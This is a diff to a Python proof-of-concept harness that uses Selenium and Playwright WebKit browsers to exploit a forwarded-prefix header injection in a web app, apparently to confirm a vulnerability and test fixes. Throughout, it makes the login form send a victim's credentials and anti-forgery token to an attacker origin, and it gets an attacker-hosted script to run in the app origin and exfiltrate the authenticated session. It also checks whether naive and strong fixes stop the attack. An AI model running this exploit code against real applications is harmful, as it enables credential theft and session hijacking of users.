@@ -198,22 +198,22 @@ def browser_capture(base, variant_id, insecure=False):
     return out
 
 
-def in_origin_script_arm():
+def in_origin_script_arm(base=API, variant=None, label=""):
     """Authenticated victim browser loads the hostile-prefix page; attacker-hosted script must
     execute in the application origin and exfiltrate the authenticated session readback."""
-    out = {}
+    out = {"base": base, "variant": variant or "V2", "label": label}
     d = new_chrome()
     try:
-        d.get(API + "/Account/Login")
+        d.get(base + "/Account/Login")
         d.find_element(By.ID, "username").send_keys("victim")
         d.find_element(By.ID, "password").send_keys("INERT-CANARY-PASSWORD-123")
         d.find_element(By.ID, "signin").click()
         WebDriverWait(d, 25).until(lambda x: "/Portal" in (x.current_url or ""))
         before = len(attacker_summary().get("exfils") or [])
         d.execute_cdp_cmd("Network.setExtraHTTPHeaders",
-                          {"headers": {"X-Forwarded-Prefix": VARIANTS["V2"]}})
-        d.get(API + "/")
-        out["script_src"] = js(d, "() => { const s=document.querySelectorAll('script[src]'); for (const e of s) { if (e.src.indexOf('5399')>=0) return e.src; } return null; }")
+                          {"headers": {"X-Forwarded-Prefix": VARIANTS[variant or "V2"]}})
+        d.get(base + "/")
+        out["script_src"] = js(d, "var s=document.querySelectorAll('script[src]'); for (var i=0;i<s.length;i++){ if (s[i].src.indexOf('5399')>=0) return s[i].src; } return null;")
         deadline = time.time() + 40
         exfil = None
         while time.time() < deadline:
@@ -237,8 +237,10 @@ def in_origin_script_arm():
 
 
 def webkit_arm():
-    """WebKit engine (Safari engine family) on macOS: variant resolution + credential capture,
-    and in-origin execution from the hostile page."""
+    """WebKit engine (Safari engine family, via Playwright WebKit) on macOS: (a) the V1
+    double-slash variant resolves to the attacker authority and the WebKit browser submits the
+    app's credentials + token to the inert attacker origin; (b) the V2 backslash variant is
+    raw in Url.Content, so the attacker-hosted script executes in the application origin."""
     out = {"engine": "webkit"}
     try:
         from playwright.sync_api import sync_playwright
@@ -251,16 +253,17 @@ def webkit_arm():
         except Exception as e:
             out["unavailable"] = "webkit launch failed: %r" % (e,)
             return out
-        ctx = browser.new_context(extra_http_headers={"X-Forwarded-Prefix": VARIANTS["V2"]})
-        page = ctx.new_page()
         try:
+            # (a) V1 credential+token capture
+            ctx = browser.new_context(extra_http_headers={"X-Forwarded-Prefix": VARIANTS["V1"]})
+            page = ctx.new_page()
+            before = len(attacker_summary().get("logins") or [])
             page.goto(API + "/Account/Login", timeout=30000)
-            out["action_attr"] = page.eval_on_selector("#loginForm", "e => e.getAttribute('action')")
-            out["action_prop"] = page.eval_on_selector("#loginForm", "e => e.action")
-            out["dom_token_sha256"] = page.eval_on_selector(
+            out["v1_action_attr"] = page.eval_on_selector("#loginForm", "e => e.getAttribute('action')")
+            out["v1_action_prop"] = page.eval_on_selector("#loginForm", "e => e.action")
+            out["v1_dom_token_sha256"] = page.eval_on_selector(
                 "input[name=__RequestVerificationToken]",
                 "e => crypto.subtle.digest('SHA-256', new TextEncoder().encode(e.value)).then(b => Array.from(new Uint8Array(b)).map(x => x.toString(16).padStart(2,'0')).join(''))")
-            before = len(attacker_summary().get("logins") or [])
             page.fill("#username", "victim")
             page.fill("#password", "INERT-CANARY-PASSWORD-123")
             try:
@@ -268,22 +271,46 @@ def webkit_arm():
                 page.wait_for_timeout(1500)
             except Exception:
                 pass
-            out["url_after_submit"] = page.url
-            summary = attacker_summary()
-            logins = (summary.get("logins") or [])[before:]
+            out["v1_url_after_submit"] = page.url
+            logins = (attacker_summary().get("logins") or [])[before:]
             if logins:
                 e = logins[-1]
-                out.update({"attacker_received": True, "username": e.get("username"),
-                            "token_len": e.get("token_len"), "body_len": e.get("body_len"),
-                            "token_sha256": e.get("token_sha256"),
-                            "token_hash_match": e.get("token_sha256") == out.get("dom_token_sha256")})
+                out.update({"v1_attacker_received": True, "v1_username": e.get("username"),
+                            "v1_token_len": e.get("token_len"), "v1_body_len": e.get("body_len"),
+                            "v1_token_hash_match": e.get("token_sha256") == out.get("v1_dom_token_sha256")})
             else:
-                out["attacker_received"] = False
+                out["v1_attacker_received"] = False
+            ctx.close()
+            # (b) V2 in-origin script execution (Content-path backslash variant)
+            ctx2 = browser.new_context(extra_http_headers={})
+            page2 = ctx2.new_page()
+            page2.goto(API + "/Account/Login", timeout=30000)
+            page2.fill("#username", "victim")
+            page2.fill("#password", "INERT-CANARY-PASSWORD-123")
+            page2.click("#signin")
+            page2.wait_for_url(__import__("re").compile(r"/Portal"), timeout=25000)
+            before_x = len(attacker_summary().get("exfils") or [])
+            ctx3 = browser.new_context(extra_http_headers={"X-Forwarded-Prefix": VARIANTS["V2"]})
+            page3 = ctx3.new_page()
+            page3.goto(API + "/", timeout=30000)
+            out["v2_script_src"] = page3.evaluate(
+                "() => { const s=document.querySelectorAll('script[src]'); for (const e of s) { if (e.src.indexOf('5399')>=0) return e.src; } return null; }")
+            exfil = None
+            deadline = time.time() + 40
+            while time.time() < deadline:
+                ex = (attacker_summary().get("exfils") or [])[before_x:]
+                if ex:
+                    exfil = ex[-1]
+                    break
+                time.sleep(0.7)
+            out["v2_in_origin_exec"] = bool(exfil)
+            out["v2_exfil_user"] = ((exfil or {}).get("exfil_user"))
+            out["v2_whoami"] = (((exfil or {}).get("payload") or {}).get("whoami"))
+            ctx2.close(); ctx3.close()
         except Exception as e:
             out["error"] = repr(e)[:300]
         finally:
             try:
-                ctx.close()
                 browser.close()
             except Exception:
                 pass
@@ -331,8 +358,13 @@ def main():
         log_json("BROWSER_%s_STRONG_FIX" % vid, browser_capture(STRONG, vid))
     log_json("BROWSER_V2_UNTRUSTED_PEER", browser_capture(UNTRUSTED, "V2"))
 
-    # 3. in-origin script execution with the backslash variant.
-    log_json("IN_ORIGIN_SCRIPT", in_origin_script_arm())
+    # 3. in-origin script execution with the backslash variant on the stock consumer set,
+    #    plus the naive-fix (must still execute: the Content-path variant evades a "//"-only
+    #    check) and the strong-fix (must not execute) controls.
+    log_json("IN_ORIGIN_SCRIPT_V2_STOCK", in_origin_script_arm(API, "V2", "stock"))
+    log_json("IN_ORIGIN_SCRIPT_V1_STOCK", in_origin_script_arm(API, "V1", "stock"))
+    log_json("IN_ORIGIN_SCRIPT_V2_NAIVE_FIX", in_origin_script_arm(NAIVE, "V2", "naive_fix"))
+    log_json("IN_ORIGIN_SCRIPT_V2_STRONG_FIX", in_origin_script_arm(STRONG, "V2", "strong_fix"))
 
     # 4. macOS: WebKit engine arm (Linux x64 WebKit is measured in the main workflow fleet).
     if sys.platform == "darwin":
